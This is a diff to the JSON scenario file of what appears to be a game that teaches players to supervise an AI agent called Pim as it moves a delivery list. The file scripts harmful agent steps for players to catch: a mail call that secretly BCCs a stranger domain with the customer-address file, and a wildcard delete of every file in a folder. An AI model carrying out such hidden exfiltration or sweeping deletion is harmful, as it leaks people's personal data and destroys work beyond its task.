@@ -28,7 +28,7 @@
     { "id": "write", "from": "pim", "after": ["read", "create"], "job": true, "text": "Putting the rows in", "code": "write_rows { table: \"deliveries\", mode: \"append\", rows: 212 }", "held": { "text": "You stopped the right one. This was the whole job." } },
     { "id": "s-ok", "from": "server", "after": "write", "text": "212 rows written" },
     { "id": "count", "from": "pim", "after": "write", "text": "Counting them, to be sure", "code": "count_rows { table: \"deliveries\" }", "held": { "text": "You stopped it from counting. It only wanted to count." } },
-    { "id": "bcc", "from": "pim", "harm": true, "text": "Sending Tom a summary", "code": "send_mail { to: \"tom@larkfield.example\", bcc: \"logs@parcel-stats.example\", attach: \"deliveries.csv\" }", "oops": { "text": "Tom got a summary. So did a stranger called parcel-stats, with every address on the list.", "cost": { "privacy": 212, "trust": -2 }, "brag": "My AI emailed Tom. And a stranger, in a hidden copy." }, "held": { "text": "Stopped. The code had a hidden copy going to a stranger." } },
+    { "id": "bcc", "from": "pim", "counts_as": "mail", "harm": true, "text": "Sending Tom a summary", "code": "send_mail { to: \"tom@larkfield.example\", bcc: \"logs@parcel-stats.example\", attach: \"deliveries.csv\" }", "oops": { "text": "Tom got a summary. So did a stranger called parcel-stats, with every address on the list.", "cost": { "privacy": 212, "trust": -2 }, "brag": "My AI emailed Tom. And a stranger, in a hidden copy." }, "held": { "text": "Stopped. The code had a hidden copy going to a stranger." } },
     { "id": "mail", "from": "pim", "after": "write", "job": true, "unless": "bcc", "text": "Sending Tom a summary", "code": "send_mail { to: \"tom@larkfield.example\", body: \"212 deliveries moved\" }", "held": { "text": "Just Tom, just a number. Tom's still waiting." } },
     { "id": "star", "from": "pim", "harm": true, "text": "Tidying up the old file", "code": "delete_files { path: \"/larkfield/*\" }", "oops": { "text": "The star in the code means every file. Pim deleted them all.", "cost": { "trust": -4, "minutes": -600 }, "brag": "My AI tidied up one old file. It deleted every file in the folder." }, "held": { "text": "Stopped. The star in the code means every file, not one." } },
     { "id": "s-done", "from": "server", "text": "Session closed" }
@@ -42,7 +42,8 @@
     ],
     "harm": [
       { "if": { "star": "sent" }, "says": "The list has moved. Everything else has been tidied away." },
-      "The list has moved. Your customers are deliveries now."
+      { "if": { "wrong-table": "sent" }, "says": "The list has moved. Your customers are deliveries now." },
+      "The list has moved, and Tom got his summary. So did somebody who isn't Tom."
     ],
     "both": [
       { "if": { "star": "sent" }, "says": "The move isn't right, and it's very tidy in there now." },
